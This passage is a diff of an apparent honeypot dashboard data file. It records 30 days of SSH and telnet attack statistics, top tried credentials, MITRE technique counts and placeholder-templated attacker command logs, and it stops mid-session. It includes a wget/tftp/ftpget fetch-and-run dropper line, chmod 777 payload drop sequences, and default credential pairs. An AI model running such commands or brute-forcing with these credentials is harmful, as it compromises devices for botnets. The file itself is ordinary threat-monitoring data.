@@ -1,5 +1,5 @@
 {
-  "generated_at": "2026-12-22T18:19:21Z",
+  "generated_at": "2026-12-22T18:21:18Z",
   "window": "30 days",
   "sensor": "arapuca-sa-saopaulo-1",
   "sensor_location": {
@@ -9,8 +9,8 @@
     "country": "Brazil"
   },
   "totals": {
-    "events": 1627656,
-    "attack_events": 1260219,
+    "events": 1627721,
+    "attack_events": 1260282,
     "attackers": 5014,
     "sessions": 143160,
     "samples": 46,
@@ -18,14 +18,14 @@
     "countries_total": 126,
     "countries_truncated": false,
     "unlocated_events": 88,
-    "classified_events": 346825
+    "classified_events": 346835
   },
   "countries": [
     {
       "iso2": "VN",
       "id": "704",
       "name": "Vietnam",
-      "events": 811635,
+      "events": 811696,
       "attackers": 84
     },
     {
@@ -67,7 +67,7 @@
       "iso2": "CN",
       "id": "156",
       "name": "China",
-      "events": 7265,
+      "events": 7267,
       "attackers": 614
     },
     {
@@ -911,7 +911,7 @@
       "country": "Vietnam",
       "lat": 20.9996,
       "lon": 105.803,
-      "events": 807298,
+      "events": 807359,
       "attackers": 2
     },
     {
@@ -1428,17 +1428,17 @@
       "attackers": 19
     }
   ],
-  "located_events": 1260131,
+  "located_events": 1260194,
   "collecting_since": "2026-11-03T00:00:00Z",
   "collecting_since_exact": true,
   "passwords": [
     {
       "label": "(empty)",
-      "value": 100003
+      "value": 100004
     },
     {
       "label": "(withheld)",
-      "value": 17492
+      "value": 17497
     },
     {
       "label": "123456",
@@ -1446,15 +1446,15 @@
     },
     {
       "label": "12345",
-      "value": 4480
+      "value": 4481
     },
     {
       "label": "password",
-      "value": 4110
+      "value": 4111
     },
     {
       "label": "user",
-      "value": 3004
+      "value": 3005
     },
     {
       "label": "1234",
@@ -1464,7 +1464,7 @@
   "usernames": [
     {
       "label": "root",
-      "value": 107801
+      "value": 107809
     },
     {
       "label": "[username withheld]",
@@ -1472,11 +1472,11 @@
     },
     {
       "label": "admin",
-      "value": 12447
+      "value": 12448
     },
     {
       "label": "user",
-      "value": 6113
+      "value": 6114
     },
     {
       "label": "support",
@@ -1494,15 +1494,15 @@
     },
     {
       "label": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ...",
-      "value": 108303
+      "value": 108318
     },
     {
       "label": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts",
-      "value": 108023
+      "value": 108038
     },
     {
       "label": "cd /proc; cat <path>",
-      "value": 22900
+      "value": 22904
     },
     {
       "label": "busybox echo -ne <text> >> <file>",
@@ -1510,7 +1510,7 @@
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /tmp; rm <number>",
-      "value": 20439
+      "value": 20442
     },
     {
       "label": "busybox chmod 777 <file>; <program>; rm -rf <file>",
@@ -1520,43 +1520,43 @@
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /var; rm <number>",
-      "value": 19667
+      "value": 19670
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /var/tmp; rm <number>",
-      "value": 18949
+      "value": 18952
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /var/run; rm <number>",
-      "value": 18210
+      "value": 18213
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /dev; rm <number>",
-      "value": 17477
+      "value": 17479
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /dev/shm; rm <number>",
-      "value": 16839
+      "value": 16841
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /etc; rm <number>",
-      "value": 16199
+      "value": 16201
     },
     {
       "label": "> <path> && chmod 777 <path> && <program> && cd /mnt; rm <number>",
-      "value": 15542
+      "value": 15543
     }
   ],
   "pairs": [
     {
       "username": "root",
       "password": "",
-      "tries": 38030
+      "tries": 38031
     },
     {
       "username": "root",
       "password": "",
-      "tries": 15039,
+      "tries": 15044,
       "password_withheld": true
     },
     {
@@ -1572,17 +1572,17 @@
     {
       "username": "root",
       "password": "12345",
-      "tries": 3632
+      "tries": 3633
     },
     {
       "username": "admin",
       "password": "password",
-      "tries": 2966
+      "tries": 2967
     },
     {
       "username": "user",
       "password": "user",
-      "tries": 2949
+      "tries": 2950
     },
     {
       "username": "user",
@@ -1599,7 +1599,7 @@
     {
       "id": "T1110",
       "name": "Brute Force",
-      "events": 247005
+      "events": 247015
     },
     {
       "id": "T1070.004",
@@ -1649,34 +1649,25 @@
   ],
   "recent": [
     {
-      "at": "2026-12-22T18:15:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
+      "at": "2026-12-22T18:20:00Z",
+      "ip": "175.155.122.x",
+      "country": "CN",
+      "kind": "ssh.auth_attempt",
       "username": "root",
       "password": "",
       "command": ""
     },
     {
-      "at": "2026-12-22T18:15:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
+      "at": "2026-12-22T18:20:00Z",
+      "ip": "175.155.122.x",
+      "country": "CN",
+      "kind": "ssh.auth_attempt",
       "username": "root",
       "password": "",
       "command": ""
     },
     {
-      "at": "2026-12-22T18:15:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.auth_attempt",
@@ -1685,7 +1676,43 @@
       "command": ""
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
+      "ip": "103.153.68.x",
+      "country": "VN",
+      "kind": "telnet.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2026-12-22T18:19:00Z",
+      "ip": "103.153.68.x",
+      "country": "VN",
+      "kind": "telnet.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2026-12-22T18:19:00Z",
+      "ip": "103.153.68.x",
+      "country": "VN",
+      "kind": "telnet.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2026-12-22T18:19:00Z",
+      "ip": "103.153.68.x",
+      "country": "VN",
+      "kind": "telnet.auth_attempt",
+      "username": "root",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.auth_attempt",
@@ -1694,7 +1721,7 @@
       "command": ""
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.auth_attempt",
@@ -1703,16 +1730,7 @@
       "command": ""
     },
     {
-      "at": "2026-12-22T18:15:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.auth_attempt",
@@ -1721,202 +1739,184 @@
       "command": ""
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /mnt; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /etc; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> > <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /dev/shm; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /dev; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /var/run; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /var/tmp; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo <text>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /var; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /var/run; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /tmp; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "> <path> && chmod 777 <path> && <program> && cd /var/tmp; rm <number>"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "rm -rf <file>; rm -rf <file>"
+      "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ..."
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ..."
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox wget <url> -O- | sh; busybox tftp -g <ip> -r <file> <text> | sh; busybox ftpget <ip> <file> && sh <file> ..."
+      "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ..."
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
+      "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> > <file>"
+      "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ..."
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "> <path> && chmod 777 <path> && <program> && cd /root; rm <number>"
+      "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts"
     },
     {
-      "at": "2026-12-22T18:15:00Z",
+      "at": "2026-12-22T18:19:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> >> <file>"
-    },
-    {
-      "at": "2026-12-22T18:11:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
-      "kind": "ssh.auth_attempt",
-      "username": "admin",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-22T18:11:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
-      "kind": "ssh.auth_attempt",
-      "username": "admin",
-      "password": "",
-      "command": ""
+      "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ..."
     }
   ],
   "truncated": {
@@ -1931,389 +1931,878 @@
   },
   "daily": [
     {
-      "at": "2026-11-23T18:19:09Z",
-      "count": 7052,
+      "at": "2026-11-23T18:21:09Z",
+      "count": 7046,
       "partial": false
     },
     {
-      "at": "2026-11-24T18:19:09Z",
-      "count": 23829,
+      "at": "2026-11-24T18:21:09Z",
+      "count": 23839,
       "partial": false
     },
     {
-      "at": "2026-11-25T18:19:09Z",
-      "count": 29907,
+      "at": "2026-11-25T18:21:09Z",
+      "count": 29918,
       "partial": false
     },
     {
-      "at": "2026-11-26T18:19:09Z",
-      "count": 29375,
+      "at": "2026-11-26T18:21:09Z",
+      "count": 29354,
       "partial": false
     },
     {
-      "at": "2026-11-27T18:19:09Z",
+      "at": "2026-11-27T18:21:09Z",
       "count": 0,
       "partial": false
     },
     {
-      "at": "2026-11-28T18:19:09Z",
+      "at": "2026-11-28T18:21:09Z",
       "count": 0,
       "partial": false
     },
     {
-      "at": "2026-11-29T18:19:09Z",
-      "count": 18112,
+      "at": "2026-11-29T18:21:09Z",
+      "count": 18116,
       "partial": false
     },
     {
-      "at": "2026-11-30T18:19:09Z",
-      "count": 17438,
+      "at": "2026-11-30T18:21:09Z",
+      "count": 17459,
       "partial": false
     },
     {
-      "at": "2026-12-01T18:19:09Z",
-      "count": 16188,
+      "at": "2026-12-01T18:21:09Z",
+      "count": 16176,
       "partial": false
     },
     {
-      "at": "2026-12-02T18:19:09Z",
-      "count": 16132,
+      "at": "2026-12-02T18:21:09Z",
+      "count": 16133,
       "partial": false
     },
     {
-      "at": "2026-12-03T18:19:09Z",
-      "count": 11070,
+      "at": "2026-12-03T18:21:09Z",
+      "count": 11058,
       "partial": false
     },
     {
-      "at": "2026-12-04T18:19:09Z",
-      "count": 18766,
+      "at": "2026-12-04T18:21:09Z",
+      "count": 18771,
       "partial": false
     },
     {
-      "at": "2026-12-05T18:19:09Z",
-      "count": 17141,
+      "at": "2026-12-05T18:21:09Z",
+      "count": 17142,
       "partial": false
     },
     {
-      "at": "2026-12-06T18:19:09Z",
-      "count": 29889,
+      "at": "2026-12-06T18:21:09Z",
+      "count": 29881,
       "partial": false
     },
     {
-      "at": "2026-12-07T18:19:09Z",
-      "count": 23896,
+      "at": "2026-12-07T18:21:09Z",
+      "count": 23953,
       "partial": false
     },
     {
-      "at": "2026-12-08T18:19:09Z",
-      "count": 12690,
+      "at": "2026-12-08T18:21:09Z",
+      "count": 12639,
       "partial": false
     },
     {
-      "at": "2026-12-09T18:19:09Z",
-      "count": 17062,
+      "at": "2026-12-09T18:21:09Z",
+      "count": 17125,
       "partial": false
     },
     {
-      "at": "2026-12-10T18:19:09Z",
-      "count": 77883,
+      "at": "2026-12-10T18:21:09Z",
+      "count": 77928,
       "partial": false
     },
     {
-      "at": "2026-12-11T18:19:09Z",
-      "count": 91749,
+      "at": "2026-12-11T18:21:09Z",
+      "count": 91761,
       "partial": false
     },
     {
-      "at": "2026-12-12T18:19:09Z",
-      "count": 115625,
+      "at": "2026-12-12T18:21:09Z",
+      "count": 115506,
       "partial": false
     },
     {
-      "at": "2026-12-13T18:19:09Z",
-      "count": 107655,
+      "at": "2026-12-13T18:21:09Z",
+      "count": 107667,
       "partial": false
     },
     {
-      "at": "2026-12-14T18:19:09Z",
-      "count": 95616,
+      "at": "2026-12-14T18:21:09Z",
+      "count": 95617,
       "partial": false
     },
     {
-      "at": "2026-12-15T18:19:09Z",
-      "count": 104328,
+      "at": "2026-12-15T18:21:09Z",
+      "count": 104334,
       "partial": false
     },
     {
-      "at": "2026-12-16T18:19:09Z",
-      "count": 118360,
+      "at": "2026-12-16T18:21:09Z",
+      "count": 118482,
       "partial": false
     },
     {
-      "at": "2026-12-17T18:19:09Z",
-      "count": 121868,
+      "at": "2026-12-17T18:21:09Z",
+      "count": 121961,
       "partial": false
     },
     {
-      "at": "2026-12-18T18:19:09Z",
-      "count": 135256,
+      "at": "2026-12-18T18:21:09Z",
+      "count": 135199,
       "partial": false
     },
     {
-      "at": "2026-12-19T18:19:09Z",
-      "count": 146495,
+      "at": "2026-12-19T18:21:09Z",
+      "count": 146504,
       "partial": false
     },
     {
-      "at": "2026-12-20T18:19:09Z",
-      "count": 93726,
+      "at": "2026-12-20T18:21:09Z",
+      "count": 93618,
       "partial": false
     },
     {
-      "at": "2026-12-21T18:19:09Z",
-      "count": 104228,
+      "at": "2026-12-21T18:21:09Z",
+      "count": 104208,
       "partial": false
     }
   ],
   "hourly": [
     {
-      "at": "2026-12-20T19:19:09Z",
-      "count": 3668,
+      "at": "2026-12-20T19:21:09Z",
+      "count": 3751,
       "partial": false
     },
     {
-      "at": "2026-12-20T20:19:09Z",
-      "count": 5916,
+      "at": "2026-12-20T20:21:09Z",
+      "count": 5851,
       "partial": false
     },
     {
-      "at": "2026-12-20T21:19:09Z",
-      "count": 3989,
+      "at": "2026-12-20T21:21:09Z",
+      "count": 3911,
       "partial": false
     },
     {
-      "at": "2026-12-20T22:19:09Z",
-      "count": 3115,
+      "at": "2026-12-20T22:21:09Z",
+      "count": 3150,
       "partial": false
     },
     {
-      "at": "2026-12-20T23:19:09Z",
-      "count": 4752,
+      "at": "2026-12-20T23:21:09Z",
+      "count": 4718,
       "partial": false
     },
     {
-      "at": "2026-12-21T00:19:09Z",
-      "count": 3067,
+      "at": "2026-12-21T00:21:09Z",
+      "count": 3229,
       "partial": false
     },
     {
-      "at": "2026-12-21T01:19:09Z",
-      "count": 3363,
+      "at": "2026-12-21T01:21:09Z",
+      "count": 3229,
       "partial": false
     },
     {
-      "at": "2026-12-21T02:19:09Z",
-      "count": 3373,
+      "at": "2026-12-21T02:21:09Z",
+      "count": 3323,
       "partial": false
     },
     {
-      "at": "2026-12-21T03:19:09Z",
-      "count": 3062,
+      "at": "2026-12-21T03:21:09Z",
+      "count": 3129,
       "partial": false
     },
     {
-      "at": "2026-12-21T04:19:09Z",
-      "count": 4065,
+      "at": "2026-12-21T04:21:09Z",
+      "count": 4089,
       "partial": false
     },
     {
-      "at": "2026-12-21T05:19:09Z",
-      "count": 4712,
+      "at": "2026-12-21T05:21:09Z",
+      "count": 4813,
       "partial": false
     },
     {
-      "at": "2026-12-21T06:19:09Z",
-      "count": 3406,
+      "at": "2026-12-21T06:21:09Z",
+      "count": 3248,
       "partial": false
     },
     {
-      "at": "2026-12-21T07:19:09Z",
-      "count": 3614,
+      "at": "2026-12-21T07:21:09Z",
+      "count": 3569,
       "partial": false
     },
     {
-      "at": "2026-12-21T08:19:09Z",
-      "count": 4172,
+      "at": "2026-12-21T08:21:09Z",
+      "count": 4196,
       "partial": false
     },
     {
-      "at": "2026-12-21T09:19:09Z",
-      "count": 3696,
+      "at": "2026-12-21T09:21:09Z",
+      "count": 3716,
       "partial": false
     },
     {
-      "at": "2026-12-21T10:19:09Z",
-      "count": 3354,
+      "at": "2026-12-21T10:21:09Z",
+      "count": 3689,
       "partial": false
     },
     {
-      "at": "2026-12-21T11:19:09Z",
-      "count": 4190,
+      "at": "2026-12-21T11:21:09Z",
+      "count": 4043,
       "partial": false
     },
     {
-      "at": "2026-12-21T12:19:09Z",
-      "count": 4617,
+      "at": "2026-12-21T12:21:09Z",
+      "count": 4460,
       "partial": false
     },
     {
-      "at": "2026-12-21T13:19:09Z",
-      "count": 3787,
+      "at": "2026-12-21T13:21:09Z",
+      "count": 3719,
       "partial": false
     },
     {
-      "at": "2026-12-21T14:19:09Z",
-      "count": 3455,
+      "at": "2026-12-21T14:21:09Z",
+      "count": 3499,
       "partial": false
     },
     {
-      "at": "2026-12-21T15:19:09Z",
-      "count": 3819,
+      "at": "2026-12-21T15:21:09Z",
+      "count": 4189,
       "partial": false
     },
     {
-      "at": "2026-12-21T16:19:09Z",
-      "count": 2706,
+      "at": "2026-12-21T16:21:09Z",
+      "count": 2351,
       "partial": false
     },
     {
-      "at": "2026-12-21T17:19:09Z",
-      "count": 5751,
+      "at": "2026-12-21T17:21:09Z",
+      "count": 5762,
       "partial": false
     },
     {
-      "at": "2026-12-21T18:19:09Z",
-      "count": 6307,
+      "at": "2026-12-21T18:21:09Z",
+      "count": 6630,
       "partial": false
     },
     {
-      "at": "2026-12-21T19:19:09Z",
-      "count": 5671,
+      "at": "2026-12-21T19:21:09Z",
+      "count": 5290,
       "partial": false
     },
     {
-      "at": "2026-12-21T20:19:09Z",
-      "count": 3578,
+      "at": "2026-12-21T20:21:09Z",
+      "count": 3913,
       "partial": false
     },
     {
-      "at": "2026-12-21T21:19:09Z",
-      "count": 3725,
+      "at": "2026-12-21T21:21:09Z",
+      "count": 3760,
       "partial": false
     },
     {
-      "at": "2026-12-21T22:19:09Z",
-      "count": 5873,
+      "at": "2026-12-21T22:21:09Z",
+      "count": 5501,
       "partial": false
     },
     {
-      "at": "2026-12-21T23:19:09Z",
-      "count": 3001,
+      "at": "2026-12-21T23:21:09Z",
+      "count": 3213,
       "partial": false
     },
     {
-      "at": "2026-12-22T00:19:09Z",
-      "count": 3013,
+      "at": "2026-12-22T00:21:09Z",
+      "count": 2788,
       "partial": false
     },
     {
-      "at": "2026-12-22T01:19:09Z",
-      "count": 3482,
+      "at": "2026-12-22T01:21:09Z",
+      "count": 3726,
       "partial": false
     },
     {
-      "at": "2026-12-22T02:19:09Z",
-      "count": 3343,
+      "at": "2026-12-22T02:21:09Z",
+      "count": 3153,
       "partial": false
     },
     {
-      "at": "2026-12-22T03:19:09Z",
-      "count": 4120,
+      "at": "2026-12-22T03:21:09Z",
+      "count": 4082,
       "partial": false
     },
     {
-      "at": "2026-12-22T04:19:09Z",
-      "count": 3420,
+      "at": "2026-12-22T04:21:09Z",
+      "count": 3872,
       "partial": false
     },
     {
-      "at": "2026-12-22T05:19:09Z",
-      "count": 4576,
+      "at": "2026-12-22T05:21:09Z",
+      "count": 4254,
       "partial": false
     },
     {
-      "at": "2026-12-22T06:19:09Z",
-      "count": 6434,
+      "at": "2026-12-22T06:21:09Z",
+      "count": 6501,
       "partial": false
     },
     {
-      "at": "2026-12-22T07:19:09Z",
-      "count": 4573,
+      "at": "2026-12-22T07:21:09Z",
+      "count": 4520,
       "partial": false
     },
     {
-      "at": "2026-12-22T08:19:09Z",
-      "count": 8669,
+      "at": "2026-12-22T08:21:09Z",
+      "count": 8551,
       "partial": false
     },
     {
-      "at": "2026-12-22T09:19:09Z",
-      "count": 4300,
+      "at": "2026-12-22T09:21:09Z",
+      "count": 4443,
       "partial": false
     },
     {
-      "at": "2026-12-22T10:19:09Z",
-      "count": 2924,
+      "at": "2026-12-22T10:21:09Z",
+      "count": 2730,
       "partial": false
     },
     {
-      "at": "2026-12-22T11:19:09Z",
-      "count": 4467,
+      "at": "2026-12-22T11:21:09Z",
+      "count": 4633,
       "partial": false
     },
     {
-      "at": "2026-12-22T12:19:09Z",
-      "count": 3538,
+      "at": "2026-12-22T12:21:09Z",
+      "count": 3497,
       "partial": false
     },
     {
-      "at": "2026-12-22T13:19:09Z",
-      "count": 3385,
+      "at": "2026-12-22T13:21:09Z",
+      "count": 3280,
       "partial": false
     },
     {
-      "at": "2026-12-22T14:19:09Z",
-      "count": 4426,
+      "at": "2026-12-22T14:21:09Z",
+      "count": 4594,
       "partial": false
     },
     {
-      "at": "2026-12-22T15:19:09Z",
-      "count": 3802,
+      "at": "2026-12-22T15:21:09Z",
+      "count": 3630,
       "partial": false
     },
     {
-      "at": "2026-12-22T16:19:09Z",
-      "count": 3415,
+      "at": "2026-12-22T16:21:09Z",
+      "count": 3641,
       "partial": false
     },
     {
-      "at": "2026-12-22T17:19:09Z",
-      "count": 4186,
+      "at": "2026-12-22T17:21:09Z",
+      "count": 4006,
       "partial": false
     }
   ],
   "sessions": [
+    {
+      "country": "VN",
+      "ip": "103.153.68.x",
+      "service": "telnet",
+      "started_at": "2026-12-12T22:26:40Z",
+      "commands": [
+        {
+          "seq": 1,
+          "command": "cd /proc; cat <path>",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:40Z"
+        },
+        {
+          "seq": 2,
+          "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ...",
+          "since_prev_ms": 672,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 3,
+          "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 4,
+          "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ...",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 5,
+          "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 6,
+          "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ...",
+          "since_prev_ms": 5,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 7,
+          "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 8,
+          "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ...",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 9,
+          "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 10,
+          "command": "for <text> in <path>; do <program>; if <program> -r <text>; then <program>; while <program> <text> -r <text>; do <program> ...",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:41Z"
+        },
+        {
+          "seq": 11,
+          "command": "while <program> -r <text>; do <program> <variable> in <path> ) <program>; <program> <text>;;; <program>; done < /proc/mounts",
+          "since_prev_ms": 875,
+          "at": "2026-12-12T22:26:42Z"
+        },
+        {
+          "seq": 12,
+          "command": "> <path> && chmod 777 <path> && <program> && cd /tmp; rm <number>",
+          "since_prev_ms": 0,
+          "at": "2026-12-12T22:26:42Z"
+        },
+        {
+          "seq": 13,
+          "command": "> <path> && chmod 777 <path> && <program> && cd /var; rm <number>",
+          "since_prev_ms": 367,
+          "at": "2026-12-12T22:26:42Z"
+        },
+        {
+          "seq": 14,
+          "command": "> <path> && chmod 777 <path> && <program> && cd /var/tmp; rm <number>",
+          "since_prev_ms": 312,
+          "at": "2026-12-12T22:26:42Z"
+        },
+        {
+          "seq": 15,
+          "command": "> <path> && chmod 777 <path> && <program> && cd /var/run; rm <number>",
+          "since_prev_ms": 338,
+          "at": "2026-12-12T22:26:43Z"
+        },
+        {
+          "seq": 16,
+          "command": "> <path> && chmod 777 <path> && <program> && cd /dev; rm <number>",
+          "since_prev_ms": 339,
+          "at": "2026-12-12T22:26:43Z"
+        },
+        {
+          "seq": 17,
